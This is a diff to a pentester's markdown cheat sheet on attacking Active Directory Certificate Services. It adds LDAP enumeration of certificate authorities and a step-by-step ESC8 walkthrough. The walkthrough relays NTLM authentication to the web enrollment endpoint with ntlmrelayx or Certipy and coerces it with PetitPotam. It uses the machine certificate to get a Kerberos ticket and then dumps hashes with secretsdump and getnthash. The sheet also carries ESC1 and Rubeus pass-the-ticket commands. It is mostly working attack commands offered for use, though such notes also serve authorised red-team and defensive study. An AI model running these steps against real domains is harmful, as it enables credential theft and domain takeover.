@@ -2,6 +2,12 @@ https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf
 
 # Enumeration
 
+## LDAP search to enumerate certificate authorities
+
+```
+ldapsearch -x -b "CN=Enrollment Services,CN=Public Key Services,CN=Services,cn=Configuration,dc=<company name>,cd=<.com>" -H ldap://<ip> -D <username> -W "objectclass=pKIEnrollmentService"
+```
+
 ## Certify 
 
 https://github.com/GhostPack/Certify
@@ -24,7 +30,7 @@ certify.exe find /vulnerable
 certipy find -u <username> -p <password> -dc-ip <ip> 
 ```
 
-# ESC1 Attack
+# ESC1 Attack 
 
 * CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT flag is enabled
 * Client Authentication EKU
@@ -59,6 +65,90 @@ cat cert.pfx | base64 -w 0
 Rubeus.exe asktgt /user:<username> /certficate:<location of .pfx> /nowrap /ptt
 Rubeus.exe asktgt /user:<username> /certificate:<base64 hash of certificate> /nowrap /ptt
 ```
+
+# ESC8 Attack
+
+* HTTP Enrollment interface is accessible and supports NTLM authentication
+    * `http://<hostanme>/certsrv`
+* Requires at least one certificate that allows for domain computer enrollment and client authentication
+
+* Relay authentication to ADCS , for example using PetitPotam against a domain controller to NTLMRelayx and then onto ADCS. 
+    * Use the `DomainController` template for domain controller. 
+* Generates a certificate for the machine account on the target
+* Use certificate to get a TGT.
+* You cannot relay a NTLM auth to the originating machine, so if the DC is also the CA then it's not possible.
+
+## Manual walkthrough
+
+https://www.youtube.com/watch?v=QUTXge-9lRo
+
+* See if HTTP web enrollment is enabled
+    * Check for 401 Unauthorized and WW-Authenticate: NTLM headers 
+
+```
+curl -I http://<certificate authority>/certsrv/
+```
+
+* Setup the NTLM relay
+
+```
+ntlmrelayx -debug -smb2support -t http://<hostname>/certsrv/certfnsh.asp --template <tempalte name> --adcs
+```
+
+* Coerce authentication to the relay (PetitPotam, Print Spooler, DFSCoerce etc)
+* NTLM relay will present a Base64 certificate for the machine account. Save this to a file. 
+* Request a TGT 
+
+```
+gettgtpkinit.py -pfx-base $(cat certFile) "<domain>/<machinename>$" "finename.ccache" -dc-ip <DC IP>
+```
+
+* Export ccache 
+
+```
+export KRB5CCNAME=<filename.ccache>
+```
+
+* Use the kerberos ticket with other tools such as secretsdump and getnthash.py
+
+```
+secretsdump -k '<domain name>/<machine account>$@<domain controller>' -debug -dc-ip <DC IP> -just-dc-user <username>
+```
+
+```
+getnthash.py <domain>/<machinename>\$ -key <key from gettgtpkinit output> -dc-ip <DC IP>
+```
+
+
+## Automated walkthrough - Certipy
+
+* Enumerate vulnerabilities
+
+```
+certipy find -u <username> -p <password> -dc-ip <DC IP> 
+```
+
+* Run certipy with relay command
+
+```
+certipy relay -template <template name> -ca <CA> 
+```
+
+* Coerce authentication to the machine running certipy (PetitPotam, Print Spooler, DFSCoerce etc)
+* .pfx file will be saved to the folder. 
+
+* run certipy with auth command to get the hash for the machine account
+
+```
+certipy auth -pfx <pfx file> -dc-ip <DC IP>
+```
+
+
+
+
+
+
+
 
 
 
